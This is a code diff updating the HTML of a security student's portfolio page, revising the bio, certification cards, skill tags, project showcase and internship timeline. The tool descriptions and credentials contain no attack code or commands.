-                <i class="fas fa-file-invoice mr-1"></i>View Certificate Scan
-              </button>
-            </div>
-          </div>
-        </div>
-
-        <!-- Academic Foundation & Specialized Technical Engineering -->
-        <div class="col-lg-6 mb-4">
-          <div class="cert-secondary-card">
-            <div class="d-flex align-items-center justify-content-between mb-3">
-              <div class="d-flex align-items-center gap-3">
-                <div style="width: 48px; height: 48px; border-radius: 12px; background: rgba(234, 179, 8, 0.15); border: 1px solid rgba(234, 179, 8, 0.3); display: flex; align-items: center; justify-content: center; color: #facc15; font-size: 1.4rem;">
-                  <i class="fas fa-graduation-cap"></i>
-                </div>
-                <div>
-                  <h5 class="text-white font-weight-bold mb-0">B.Tech — Cyber Security &amp; Forensics</h5>
-                  <span class="text-muted small">Sandip University, Nashik &bull; Semester 6 GPA: 7.42/10</span>
-                </div>
-              </div>
-              <span class="badge badge-warning" style="background: rgba(234, 179, 8, 0.2); color: #fef08a; border: 1px solid rgba(234, 179, 8, 0.35);">DEGREE</span>
-            </div>
-            <ul class="list-unstyled text-muted small mb-3" style="line-height: 1.7; flex: 1;">
-              <li><i class="fas fa-check text-danger mr-2"></i><strong>Academic Specialization</strong> — 4-Year B.Tech in Cyber Security &amp; Forensics (Sandip University, 2023–2027).</li>
-              <li><i class="fas fa-check text-danger mr-2"></i><strong>Montoya Tool Architecture</strong> — Engineered RoleTrace using native Java 17/21 for automated BOLA/IDOR auditing.</li>
-              <li><i class="fas fa-check text-danger mr-2"></i><strong>Statistical Blind SQLi Engine</strong> — Developed BlindStrike v8.0.0 in Python 3 using Interquartile Range (IQR) noise filtration.</li>
-              <li><i class="fas fa-check text-danger mr-2"></i><strong>Evidentiary Forensics Standards</strong> — ISO/IEC 27037 chain-of-custody protocols executed in 15+ live cybercrime investigations.</li>
-            </ul>
-            <div style="font-size: 0.8rem; color: #94a3b8;">
-              <i class="fas fa-shield-halved text-danger mr-1"></i>Academic Transcripts verified &bull; Grounded in defensive &amp; offensive systems engineering.
-            </div>
-          </div>
-        </div>
-      </div>
-    </div>
-  </section>
-
-
-  <!-- About Section (Clean Sandesh 2-Column Standard — ZERO PHOTO) -->
+  <!-- About Section -->
   <section id="about">
     <div class="container">
       <h2 class="section-title">About Me</h2>
@@ -1922,10 +3290,10 @@
             <i class="fas fa-user-shield mr-2"></i>Professional Summary
           </h3>
           <p class="text-muted" style="line-height: 1.85; font-size: 1.02rem;">
-            I am a <strong>Certified Ethical Hacker (CEH v13)</strong> pursuing my <strong>B.Tech in Cyber Security &amp; Forensics (2023&ndash;2027)</strong> at Sandip University, Nashik. My core operational focus is on <strong>manual web application penetration testing (Web VAPT)</strong>, deep <strong>authorization flaw verification (IDOR / BOLA)</strong>, and <strong>custom offensive security extension architecture</strong>.
+            I am a <strong>Web Penetration Tester (VAPT)</strong> and <strong>Certified Ethical Hacker (CEH v13)</strong> pursuing my <strong>B.Tech in Cyber Security &amp; Forensics (2023&ndash;2027)</strong> at Sandip University, Nashik. My core operational focus centers on <strong>manual web application &amp; REST/GraphQL API vulnerability assessments</strong>, mapping findings to the <strong>OWASP Top 10</strong>, and <strong>custom offensive security tool development</strong>.
           </p>
           <p class="text-muted mb-0" style="line-height: 1.85; font-size: 1.02rem;">
-            Backed by operational experience investigating live cybercrime cases at the <strong>Cyber Police Station, Nashik Police Commissionerate</strong> and architecting custom offensive security tooling (<strong>RoleTrace</strong>, <strong>BlindStrike</strong>), I specialize in identifying high-severity business logic flaws, authentication bypasses, and injection vectors beyond conventional automated scanners. Every assessment strictly adheres to <strong>OWASP Top 10</strong>, <strong>OWASP WSTG</strong>, and <strong>ASVS</strong> methodologies, delivering defensible <strong>CVSS v3.1</strong>-scored reports with verified Proof-of-Concepts (PoCs) and actionable, developer-ready remediation guidance.
+            Backed by authorized security assessments at <strong>CWIL</strong>, evidentiary casework with the <strong>Cyber Police Station, Nashik Police Commissionerate</strong>, and engineering offensive security tooling (<strong>RoleTrace</strong>, <strong>BlindStrike</strong>, <strong>Reflectra</strong>), I specialize in manually verifying vulnerabilities, eliminating scanner false positives, and delivering professional <strong>CVSS v3.1</strong>-rated reports with reproducible findings and actionable remediation guidance.
           </p>
         </div>
 
@@ -1934,7 +3302,7 @@
         <div class="row">
           <!-- Column 1: Core VAPT Assessment Focus -->
           <div class="col-md-6 mb-4 mb-md-0">
-            <h5 class="text-danger font-weight-bold mb-3"><i class="fas fa-crosshairs mr-2"></i>Testing Methodologies &amp; Standards</h5>
+            <h3 class="text-danger font-weight-bold mb-3" style="font-size: 1.12rem;"><i class="fas fa-crosshairs mr-2"></i>Testing Methodologies &amp; Standards</h3>
             <ul class="list-unstyled contact-details-list">
               <li>
                 <i class="fas fa-shield-halved"></i>
@@ -2005,7 +3373,7 @@
 
         <div class="text-center mt-4 pt-2">
           <a href="#contact" class="btn btn-danger mr-3">Get In Touch</a>
-          <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/Pratik_Khairnar_Resume.pdf" download="Pratik_Khairnar_Resume.pdf" class="btn btn-outline-light">
+          <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/Pratik_Khairnar_Resume.pdf?v=20261217" target="_blank" download="Pratik Khairnar Resume.pdf" class="btn btn-outline-light">
             <i class="fas fa-file-pdf mr-2"></i>Full Resume (PDF)
           </a>
         </div>
@@ -2013,7 +3381,138 @@
     </div>
   </section>
 
-  <!-- Skills Section (Sandesh Modern Cards) -->
+  <section id="certifications">
+    <div class="container">
+      <h2 class="section-title">Industry Credentials &amp; Certifications</h2>
+      <p class="section-lead">Internationally accredited offensive security and network engineering credentials verified by EC-Council and Cisco Networking Academy.</p>
+
+      <!-- Row 1: EC-Council CEH v13 Credential Showcase -->
+      <div class="cert-master-card mb-5">
+        <div class="row align-items-center">
+          <!-- Left: Official CEH Badge Image -->
+          <div class="col-lg-4 text-center mb-4 mb-lg-0">
+            <div style="position: relative; display: inline-block;">
+              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="EC-Council Certified Ethical Hacker (CEH v13) Official Badge" class="ceh-badge-display" width="205" height="205">
+              <div style="margin-top: 14px;">
+                <span class="badge badge-danger" style="font-size: 0.85rem; padding: 6px 14px; border-radius: 20px; font-weight: 700; letter-spacing: 0.5px;">
+                  <i class="fas fa-shield-halved mr-1"></i>VERIFIED CREDENTIAL
+                </span>
+              </div>
+            </div>
+          </div>
+
+          <!-- Right: Credential Dossier & Verification -->
+          <div class="col-lg-8">
+            <div class="d-flex align-items-center justify-content-between flex-wrap gap-2 mb-2">
+              <span class="text-danger font-weight-bold" style="font-size: 0.9rem; letter-spacing: 1px; text-transform: uppercase;">
+                EC-Council Official Certification
+              </span>
+              <span style="font-size: 0.85rem; background: rgba(34, 197, 94, 0.15); color: #4ade80; border: 1px solid rgba(34, 197, 94, 0.3); padding: 3px 12px; border-radius: 20px; font-weight: 600;">
+                <i class="fas fa-check-circle mr-1"></i>ANSI 17024 Accredited
+              </span>
+            </div>
+
+            <h3 class="text-white font-weight-bold mb-2" style="font-size: 1.85rem;">
+              Certified Ethical Hacker (CEH v13)
+            </h3>
+
+            <p class="text-muted mb-3" style="font-size: 0.96rem; line-height: 1.65;">
+              Validated mastery in offensive security, practical penetration testing methodologies, vulnerability assessment, and threat vector analysis. Evaluated across 20 comprehensive security domains including Web Application Security (OWASP), System Hacking, Cryptography, Network Defense, and Malware Analysis.
+            </p>
+
+            <div class="row mb-3">
+              <div class="col-md-6 mb-2">
+                <div style="font-size: 0.85rem; color: #cbd5e1;">
+                  <strong class="text-white"><i class="fas fa-id-card text-danger mr-2"></i>Issuing Body:</strong> EC-Council
+                </div>
+                <div style="font-size: 0.85rem; color: #cbd5e1; margin-top: 5px;">
+                  <strong class="text-white"><i class="fas fa-shield-alt text-danger mr-2"></i>Curriculum:</strong> CEH v13 (AI-Augmented Ethical Hacking)
+                </div>
+              </div>
+              <div class="col-md-6 mb-2">
+                <div style="font-size: 0.85rem; color: #cbd5e1;">
+                  <strong class="text-white"><i class="fas fa-fingerprint text-danger mr-2"></i>Verification:</strong> Credential ID: ECC8042517936 (Verified)
+                </div>
+                <div style="font-size: 0.85rem; color: #cbd5e1; margin-top: 5px;">
+                  <strong class="text-white"><i class="fas fa-crosshairs text-danger mr-2"></i>Core Focus:</strong> Web VAPT &bull; Network Security &bull; Forensics
+                </div>
+              </div>
+            </div>
+
+            <div class="d-flex align-items-center flex-wrap gap-2 mt-3">
+              <button onclick="openCertModal('ceh')" class="btn btn-danger mr-2 mb-2">
+                <i class="fas fa-file-invoice mr-2"></i>View Official Certificate Scan
+              </button>
+              <a href="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" download="Pratik_Khairnar_CEH_v13_Badge.png" class="btn btn-outline-light mr-2 mb-2">
+                <i class="fas fa-download mr-2"></i>Download Badge
+              </a>
+              <a href="#skills" class="btn btn-outline-danger mb-2">
+                <i class="fas fa-arrow-down mr-2"></i>View Competencies
+              </a>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Row 2: Secondary Credentials (Cisco CCNA & Academic Foundation) -->
+      <div class="row">
+        <!-- Cisco CCNA -->
+        <div class="col-lg-6 mb-4">
+          <div class="cert-secondary-card">
+            <div class="d-flex align-items-center justify-content-between mb-3">
+              <div class="d-flex align-items-center gap-3">
+                <div style="width: 48px; height: 48px; border-radius: 12px; background: rgba(59, 130, 246, 0.15); border: 1px solid rgba(59, 130, 246, 0.3); display: flex; align-items: center; justify-content: center; color: #60a5fa; font-size: 1.4rem;">
+                  <i class="fas fa-network-wired"></i>
+                </div>
+                <div>
+                  <h3 class="text-white font-weight-bold mb-0" style="font-size: 1.15rem;">Cisco CCNA (Routing &amp; Switching)</h3>
+                  <span class="text-muted small">Cisco Networking Academy</span>
+                </div>
+              </div>
+              <span class="badge badge-primary" style="background: rgba(59, 130, 246, 0.2); color: #93c5fd; border: 1px solid rgba(59, 130, 246, 0.35);">VERIFIED</span>
+            </div>
+            <p class="text-muted small mb-3" style="line-height: 1.65; flex: 1;">
+              Enterprise network architecture, IPv4/IPv6 subnetting, TCP/IP handshake mechanics, packet inspection, VLAN segmentation, and access control list (ACL) configurations essential for high-precision network penetration testing.
+            </p>
+            <div class="d-flex align-items-center gap-2">
+              <button onclick="openCertModal('ccna')" class="btn btn-outline-light btn-sm" style="font-size: 0.82rem; padding: 6px 14px; border-radius: 20px;">
+                <i class="fas fa-file-invoice mr-1"></i>View Certificate Scan
+              </button>
+            </div>
+          </div>
+        </div>
+
+        <!-- Academic Foundation & Specialized Technical Engineering -->
+        <div class="col-lg-6 mb-4">
+          <div class="cert-secondary-card">
+            <div class="d-flex align-items-center justify-content-between mb-3">
+              <div class="d-flex align-items-center gap-3">
+                <div style="width: 48px; height: 48px; border-radius: 12px; background: rgba(234, 179, 8, 0.15); border: 1px solid rgba(234, 179, 8, 0.3); display: flex; align-items: center; justify-content: center; color: #facc15; font-size: 1.4rem;">
+                  <i class="fas fa-graduation-cap"></i>
+                </div>
+                <div>
+                  <h3 class="text-white font-weight-bold mb-0" style="font-size: 1.15rem;">B.Tech — Cyber Security &amp; Forensics</h3>
+                  <span class="text-muted small">Sandip University, Nashik &bull; Semester 6 GPA: 7.42/10</span>
+                </div>
+              </div>
+              <span class="badge badge-warning" style="background: rgba(234, 179, 8, 0.2); color: #fef08a; border: 1px solid rgba(234, 179, 8, 0.35);">DEGREE</span>
+            </div>
+            <ul class="list-unstyled text-muted small mb-3" style="line-height: 1.7; flex: 1;">
+              <li><i class="fas fa-check text-danger mr-2"></i><strong>Academic Specialization</strong> — 4-Year B.Tech in Cyber Security &amp; Forensics (Sandip University, 2023–2027).</li>
+              <li><i class="fas fa-check text-danger mr-2"></i><strong>Core Technical Coursework</strong> — Network Security, Cryptography, Application Security, Operating Systems, Database Systems &amp; Cyber Laws.</li>
+              <li><i class="fas fa-check text-danger mr-2"></i><strong>Offensive &amp; Defensive Labs</strong> — Hands-on laboratory training in vulnerability assessment, ethical hacking methodologies, and secure coding practices.</li>
+              <li><i class="fas fa-check text-danger mr-2"></i><strong>Digital Forensics &amp; Incident Response</strong> — In-depth academic training in disk forensics, memory analysis, network artifact triage, and ISO/IEC 27037 evidence handling standards.</li>
+            </ul>
+            <div style="font-size: 0.8rem; color: #94a3b8;">
+              <i class="fas fa-graduation-cap text-warning mr-1"></i>Accredited University Curriculum &bull; Grounded in defensive &amp; offensive systems engineering.
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- Skills Section -->
   <section id="skills">
     <div class="container">
       <h2 class="section-title">My Skills</h2>
@@ -2084,18 +3583,19 @@
           </div>
         </div>
 
-        <!-- 5. Security Tools & Scripting -->
+        <!-- 5. Security Tooling, Automation & OpSec -->
         <div class="col-lg-4 col-md-6 mb-4">
           <div class="skill-card-modern">
             <div class="skill-icon"><i class="fas fa-terminal"></i></div>
-            <h3 class="skill-title">Security Tooling &amp; Scripting</h3>
+            <h3 class="skill-title">Security Tooling, Automation &amp; OpSec</h3>
             <div class="skill-tags">
-              <span class="badge badge-pill badge-outline-danger">Burp Suite Professional</span>
-              <span class="badge badge-pill badge-outline-danger">Python 3 Exploit Scripting</span>
-              <span class="badge badge-pill badge-outline-danger">Linux / Bash Shell Automation</span>
+              <span class="badge badge-pill badge-outline-danger">Burp Suite Professional (Montoya API)</span>
+              <span class="badge badge-pill badge-outline-danger">Python 3 Exploit Scripting (AsyncIO)</span>
+              <span class="badge badge-pill badge-outline-danger">Linux / Bash &amp; Kali Linux Environments</span>
               <span class="badge badge-pill badge-outline-danger">SQLMap Database Extraction</span>
-              <span class="badge badge-pill badge-outline-danger">Burp Extension Engineering</span>
-              <span class="badge badge-pill badge-outline-danger">Git &amp; DevSecOps Fundamentals</span>
+              <span class="badge badge-pill badge-outline-danger">Operational Security (Proton &amp; Cryptomator)</span>
+              <span class="badge badge-pill badge-outline-danger">Browser Pentest Tooling (HackTools, TruffleHog)</span>
+              <span class="badge badge-pill badge-outline-danger">Docker &amp; DevSecOps Fundamentals</span>
             </div>
           </div>
         </div>
@@ -2119,11 +3619,11 @@
     </div>
   </section>
 
-  <!-- Interactive Cyber Terminal (CLI Simulator) -->
+  <!-- Interactive Security Console (CLI Execution Environment) -->
   <section id="terminal">
     <div class="container">
       <h2 class="section-title">Offensive Console</h2>
-      <p class="section-lead">Interactive terminal simulating real-time VAPT workflows, reconnaissance modules, authorization testing, and credentials verification.</p>
+      <p class="section-lead">Interactive security console demonstrating real-time VAPT workflows, reconnaissance modules, authorization testing, and exploit verification telemetry.</p>
 
       <div class="terminal-container">
         <!-- Window Bar -->
@@ -2179,202 +3679,109 @@
     </div>
   </section>
 
-  <!-- Projects Section (6 Core Offensive Frameworks & Tools) -->
+  <!-- Projects Section (Red Team Cyber Command & Interactive Arsenal Dossier) -->
   <section id="projects">
-    <div class="container">
-      <h2 class="section-title">My Projects</h2>
-      <p class="section-lead">Core production security tools, frameworks, and extensions developed and maintained by Pratik Khairnar.</p>
-
-      <div class="row">
-
-        <!-- 1. RoleTrace -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/authentix_extension_dashboard.webp" alt="RoleTrace" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">Burp Suite Montoya</span>
-                <span class="project-tag">34 Invariants</span>
-                <span class="project-tag">3-Way Diff IDOR</span>
-                <span class="project-tag">16 ATO Chains</span>
-              </div>
-              <h5 class="card-title">RoleTrace v3.4.0</h5>
-              <p class="card-text">
-                Pure Burp Suite Montoya extension with 34 deterministic security invariants, 3-Way Differential IDOR Engine with Soft-200 Error Disambiguation, 16 compound ATO chains, FlatLaf Darcula UI, and redacted SARIF 2.1.0 export.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/RoleTrace/" target="_blank" class="project-link" title="Live Catalog">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/RoleTrace" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
+    <div class="container-fluid px-lg-5">
+      <!-- Header with Professional Security Tooling & Telemetry -->
+      <div class="text-center mb-4">
+        <div class="tactical-kicker">
+          <i class="fas fa-terminal text-danger mr-2"></i>SECURITY TOOLS &amp; CUSTOM ARSENAL
+        </div>
+        <h2 class="section-title">Production Security Tools &amp; Arsenal</h2>
+        <p class="section-lead">Production-grade security extensions, automated exploitation frameworks, and verified offensive security tooling.</p>
+        
+        <!-- Telemetry Status Bar -->
+        <div class="arsenal-telemetry-strip">
+          <div class="telemetry-chip">
+            <span class="telemetry-label">OPEN-SOURCE SUITE:</span>
+            <span class="telemetry-val text-danger">07 VERIFIED REPOSITORIES</span>
+          </div>
+          <div class="telemetry-chip">
+            <span class="telemetry-label">SPECIALIZATIONS:</span>
+            <span class="telemetry-val text-warning">WEB VAPT &bull; API SECURITY &bull; RECON</span>
+          </div>
+          <div class="telemetry-chip">
+            <span class="telemetry-label">OFFENSIVE STACK:</span>
+            <span class="telemetry-val text-white">JAVA 17/21 (MONTOYA) &bull; PYTHON 3 &bull; BASH &bull; GO</span>
           </div>
         </div>
-
-        <!-- 2. ReconForge v5 -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/reconforge_hero_dashboard.webp" alt="ReconForge v5" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">52.6k+ Dorks</span>
-                <span class="project-tag">30 Phases</span>
-                <span class="project-tag">OSINT Recon</span>
-              </div>
-              <h5 class="card-title">ReconForge v5</h5>
-              <p class="card-text">
-                Multi-target Bug Bounty reconnaissance framework with 30 Master Phases, 52,630+ Universal Dork Vault, 
-                and tool-major CLI generator executing 100% offline client-side.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/ReconForge/" target="_blank" class="project-link" title="Live Demo">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/ReconForge" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <!-- 3. Reflectra v8.0.0 -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/reflectra_dashboard.webp" alt="Reflectra v8" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">DOM XSS</span>
-                <span class="project-tag">Python 3</span>
-                <span class="project-tag">Headless Chrome</span>
-              </div>
-              <h5 class="card-title">Reflectra v8.0.0</h5>
-              <p class="card-text">
-                Context-aware XSS scanner confirming execution via real Headless Chrome dialog evaluation with 2,600+ context-prioritized payloads and zero false positives.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/Reflectra/" target="_blank" class="project-link" title="Live Demo">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/Reflectra" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <!-- 4. BlindStrike v8.0.0 -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/blindstrike_dashboard.webp" alt="BlindStrike v8" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">Blind SQLi</span>
-                <span class="project-tag">IQR Baseline</span>
-                <span class="project-tag">Multi-DB</span>
-              </div>
-              <h5 class="card-title">BlindStrike v8.0.0</h5>
-              <p class="card-text">
-                Time-Based &amp; Boolean Blind SQL Injection framework with empirical latency baseline measurement, 
-                statistical IQR jitter filtering, and multi-threaded extraction.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/BlindStrike/" target="_blank" class="project-link" title="Live Demo">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/BlindStrike" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <!-- 5. CORSair v3.0.0 -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/corsair_dashboard.webp" alt="CORSair v3" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">CORS Auditor</span>
-                <span class="project-tag">Shannon Entropy</span>
-                <span class="project-tag">PoC Suite</span>
-              </div>
-              <h5 class="card-title">CORSair v3.0.0</h5>
-              <p class="card-text">
-                In-browser CORS misconfiguration testing tool with dynamic origin reflection verification (ACAC/ACAO), 
-                Shannon entropy token leakage calculations, and automated PoC generation.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/CORSair/" target="_blank" class="project-link" title="Live Demo">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/CORSair" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <!-- 6. WaybackLens v2.0.0 -->
-        <div class="col-lg-4 col-md-6 mb-4">
-          <div class="project-card">
-            <div class="project-img-box">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/wayback_lens_dashboard.webp" alt="WaybackLens" loading="lazy">
-            </div>
-            <div class="card-body">
-              <div class="project-tags">
-                <span class="project-tag">Chrome Ext (MV3)</span>
-                <span class="project-tag">Wayback CDX</span>
-                <span class="project-tag">Risk Ranking</span>
-              </div>
-              <h5 class="card-title">WaybackLens v2.0.0</h5>
-              <p class="card-text">
-                Wayback Machine CDX reconnaissance workspace for Chrome (MV3). Stream historical endpoints, 
-                rank by security risk, verify live 200s, and export triage targets.
-              </p>
-              <div class="project-links-container">
-                <div class="project-links">
-                  <a href="https://pratik-khairnar-sec.github.io/wayback-lens/" target="_blank" class="project-link" title="Live Demo">
-                    <i class="fas fa-link"></i>
-                  </a>
-                  <a href="https://github.com/pratik-khairnar-sec/wayback-lens" target="_blank" class="project-link" title="GitHub">
-                    <i class="fab fa-github"></i>
-                  </a>
-                </div>
-              </div>
-            </div>
-          </div>
-        </div>
-
       </div>
-    </div>
-  </section>
+
+      <!-- Arsenal Controls: Filter Tabs + Mode Switcher -->
+      <div class="arsenal-controls-bar">
+        <!-- Filter Chips -->
+        <div class="arsenal-filters" id="arsenalFilters">
+          <button class="filter-chip active" data-filter="all" onclick="filterArsenal('all')">
+            <i class="fas fa-layer-group mr-1"></i>All Arsenal <span class="chip-count">7</span>
+          </button>
+          <button class="filter-chip" data-filter="burp" onclick="filterArsenal('burp')">
+            <i class="fas fa-plug text-danger mr-1"></i>Burp Montoya <span class="chip-count">1</span>
+          </button>
+          <button class="filter-chip" data-filter="exploit" onclick="filterArsenal('exploit')">
+            <i class="fas fa-crosshairs text-danger mr-1"></i>Exploitation <span class="chip-count">2</span>
+          </button>
+          <button class="filter-chip" data-filter="api" onclick="filterArsenal('api')">
+            <i class="fas fa-network-wired text-danger mr-1"></i>API &amp; GraphQL <span class="chip-count">2</span>
+          </button>
+          <button class="filter-chip" data-filter="recon" onclick="filterArsenal('recon')">
+            <i class="fas fa-satellite-dish text-danger mr-1"></i>Recon &amp; OSINT <span class="chip-count">2</span>
+          </button>
+        </div>
+
+        <!-- View Switcher -->
+        <div class="view-switch-group">
+          <button class="view-switch-btn active" id="btnViewDossier" onclick="switchArsenalView('dossier')" title="Interactive Tool Inspector View">
+            <i class="fas fa-desktop mr-1"></i>Interactive Inspector
+          </button>
+          <button class="view-switch-btn" id="btnViewMatrix" onclick="switchArsenalView('matrix')" title="Technical Engineering Comparison Matrix">
+            <i class="fas fa-table-cells mr-1"></i>Arsenal Matrix
+          </button>
+        </div>
+      </div>
+
+      <!-- 1. INTERACTIVE TOOL INSPECTOR VIEW (Default Interactive Command Console) -->
+      <div id="arsenalDossierView" class="arsenal-dossier-layout">
+        <!-- Left: Security Tools Selector Deck -->
+        <div class="arsenal-deck" id="arsenalDeck" tabindex="0" aria-label="Security Tools Arsenal List">
+          <!-- Security tool items will be injected by JavaScript -->
+        </div>
+
+        <!-- Right: Interactive Mission Dossier & HUD Viewport -->
+        <div class="arsenal-dossier-console" id="arsenalConsole">
+          <!-- Corner Crosshairs -->
+          <div class="hud-crosshair hud-ch-tl"></div>
+          <div class="hud-crosshair hud-ch-tr"></div>
+          <div class="hud-crosshair hud-ch-bl"></div>
+          <div class="hud-crosshair hud-ch-br"></div>
+          
+          <div id="dossierContent">
+            <!-- Dynamic Content Injected Here by JS -->
+          </div>
+        </div>
+      </div>
+
+      <!-- 2. ARSENAL MATRIX VIEW (Tabular Spec Comparison) -->
+      <div id="arsenalMatrixView" class="arsenal-matrix-container" style="display: none;">
+        <table class="matrix-table">
+          <thead>
+            <tr>
+              <th>Codex ID</th>
+              <th>Tool &amp; Release</th>
+              <th>Operational Domain</th>
+              <th>Architectural Breakthrough</th>
+              <th>Verified Metric</th>
+              <th>Actions</th>
+            </tr>
+          </thead>
+          <tbody id="matrixTableBody">
+            <!-- Populated dynamically by JS -->
+          </tbody>
+        </table>
+      </div>
+  
+      </div> <!-- Closes container-fluid px-lg-5 -->
+
+    </section>
 
   <!-- Timeline / Experience Section (Clean Reverse Chronological Sequence) -->
   <section id="timeline">
@@ -2383,7 +3790,54 @@
       <p class="section-lead">Industry penetration testing experience, law enforcement cybercrime investigations, and academic training.</p>
 
       <div class="timeline-wrap">
-        <!-- 1. Cyber Crime Intern (Jan 2026 – May 2026) -->
+        <!-- 1. CWIL - Cyber Warfare Intelligence Lab (Nov 2026 – Dec 2026) -->
+        <div class="timeline-item">
+          <div class="timeline-dot"></div>
+          <div class="timeline-content">
+            <div class="timeline-header">
+              <div class="d-flex align-items-center">
+                <picture>
+                    <source srcset="https://pratik-khairnar-sec.github.io/portfolio/assets/cwil_logo.webp" type="image/webp">
+                    <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/cwil_logo.png" alt="Cyber Warfare Intelligence Lab Official Logo" class="timeline-org-logo mr-3" width="36" height="36">
+                  </picture>
+                <div>
+                  <h3 class="timeline-title mb-1">
+                    <i class="fas fa-shield-halved text-danger mr-2"></i>Penetration Testing Intern (VAPT)
+                  </h3>
+                  <div class="timeline-org">Cyber Warfare Intelligence Lab (OPC) Pvt. Ltd.</div>
+                </div>
+              </div>
+              <span class="timeline-badge">Nov 2026 &ndash; Dec 2026</span>
+            </div>
+
+            <p class="text-muted mb-2 small" style="line-height: 1.65;">
+              Performed manual Web Application, API, and Network Vulnerability Assessment &amp; Penetration Testing (VAPT) aligned with OWASP Top 10 and CVSS v3.1 standards:
+            </p>
+            <ul class="text-muted mb-3 small pl-3" style="line-height: 1.65;">
+              <li><strong>Web &amp; API Security Testing:</strong> Performed manual testing of authorised web applications, APIs and networks for <strong>OWASP Top 10</strong> flaws: injection, broken authentication, access control (<strong>IDOR/BOLA</strong>), XSS, SSRF and security misconfiguration.</li>
+              <li><strong>Recon &amp; Scanning:</strong> Mapped attack surface and entry points using <strong>Nmap</strong>, <strong>Nessus/OpenVAS</strong>, <strong>OWASP ZAP</strong> and <strong>Burp Suite</strong>.</li>
+              <li><strong>Verification &amp; Reporting:</strong> Validated scanner findings, removed false positives and proved impact with reproducible PoCs (<strong>Burp Suite</strong>, <strong>SQLMap</strong>, custom scripts); rated with <strong>CVSS v3.1</strong>, mapped to <strong>OWASP Top 10</strong>, reported with evidence and remediation.</li>
+              <li><strong>Retesting &amp; Collaboration:</strong> Supported senior testers, retested fixes to confirm closure and stayed within scope and RoE.</li>
+            </ul>
+
+            <div class="timeline-tech-stack">
+              <span class="timeline-tech-chip">Burp Suite Pro</span>
+              <span class="timeline-tech-chip">OWASP Top 10</span>
+              <span class="timeline-tech-chip">OWASP API Top 10</span>
+              <span class="timeline-tech-chip">Nmap</span>
+              <span class="timeline-tech-chip">Nessus / OpenVAS</span>
+              <span class="timeline-tech-chip">OWASP ZAP</span>
+              <span class="timeline-tech-chip">SQLMap</span>
+              <span class="timeline-tech-chip">Metasploit</span>
+              <span class="timeline-tech-chip">Kali Linux</span>
+              <span class="timeline-tech-chip">CVSS v3.1</span>
+              <span class="timeline-tech-chip">WSTG v4.2</span>
+              <span class="timeline-tech-chip">Remediation Retesting</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- 2. Cyber Crime Intern (Jan 2026 – May 2026) -->
         <div class="timeline-item">
           <div class="timeline-dot"></div>
           <div class="timeline-content">
@@ -2438,16 +3892,14 @@
             </div>
             <div class="timeline-org">EC-Council &bull; Cisco Networking Academy</div>
             <div class="d-flex align-items-center gap-3 my-2">
-              <img src="https://pratik-khairnar-sec.github.io/portfolio/assets/ceh_badge.png" alt="CEH v13 Badge" style="width: 48px; height: 48px; object-fit: contain; filter: drop-shadow(0 0 8px rgba(220,53,69,0.5));">
